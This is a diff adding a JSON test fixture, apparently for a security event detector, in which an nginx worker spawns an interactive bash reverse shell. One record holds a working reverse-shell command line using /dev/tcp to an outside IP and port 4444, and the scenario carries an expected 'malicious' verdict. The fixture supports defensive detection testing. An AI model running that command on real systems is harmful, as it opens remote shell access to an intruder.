@@ -1,0 +1,49 @@
+{
+  "scenario_id": "02_web_reverse_shell",
+  "description": "Compromised nginx worker spawning interactive bash TCP reverse shell",
+  "expected_verdict": "malicious",
+  "records": [
+    {
+      "event_id": "noise-002-static",
+      "timestamp_ns": 1733596750000000000,
+      "source": "net_flow",
+      "event_type": "http_get",
+      "source_ip": "198.51.100.24",
+      "dest_ip": "10.0.1.20",
+      "dest_port": 443,
+      "process": null,
+      "raw_summary": "GET /assets/app.js 200 OK",
+      "metrics": {
+        "failed_attempts": 0,
+        "window_seconds": 1,
+        "unique_ports": 1,
+        "packets_per_sec": 4
+      }
+    },
+    {
+      "event_id": "evt-002-web-revshell",
+      "timestamp_ns": 1733596762000000000,
+      "source": "proc_exec",
+      "event_type": "reverse_shell",
+      "source_ip": "45.142.212.61",
+      "dest_ip": "10.0.1.20",
+      "dest_port": 4444,
+      "process": {
+        "pid": 6390,
+        "ppid": 2104,
+        "name": "bash",
+        "exe": "/bin/bash",
+        "cmdline": "/bin/bash -i >& /dev/tcp/45.142.212.61/4444 0>&1",
+        "user": "www-data",
+        "parent_name": "nginx"
+      },
+      "raw_summary": "nginx child process www-data spawned interactive bash reverse shell to 45.142.212.61:4444",
+      "metrics": {
+        "failed_attempts": 0,
+        "window_seconds": 2,
+        "unique_ports": 1,
+        "packets_per_sec": 6
+      }
+    }
+  ]
+}
